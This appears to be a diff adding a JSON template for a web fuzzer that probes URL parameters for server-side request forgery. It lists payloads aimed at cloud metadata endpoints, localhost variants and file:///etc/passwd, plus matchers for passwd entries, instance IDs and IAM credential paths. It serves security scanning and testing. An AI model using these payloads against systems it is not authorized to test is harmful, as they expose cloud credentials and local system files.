@@ -1,0 +1,17 @@
+{
+  "id": "ssrf-basic",
+  "type": "fuzz", "attack": "params", "vuln_type": "ssrf",
+  "info": {"name": "Server-Side Request Forgery", "severity": "high", "type": "ssrf",
+           "description": "Parametro faz o servidor buscar URL/host interno (metadata cloud, arquivos locais).",
+           "reference": ["https://portswigger.net/web-security/ssrf"],
+           "tags": ["ssrf", "injection", "fuzz"]},
+  "payloads": [
+    "http://169.254.169.254/latest/meta-data/",
+    "http://metadata.google.internal/computeMetadata/v1/",
+    "http://127.0.0.1:80/", "http://localhost/", "file:///etc/passwd",
+    "http://[::1]/", "http://0.0.0.0:22/"],
+  "matchers_condition": "or",
+  "matchers": [
+    {"type": "regex", "part": "body", "regex": ["root:.*:0:0:", "ami-id", "instance-id", "iam/security-credentials", "computeMetadata"]},
+    {"type": "word", "part": "body", "words": ["SSH-2.0-", "Connection refused", "Failed to connect to"], "condition": "or"}]
+}
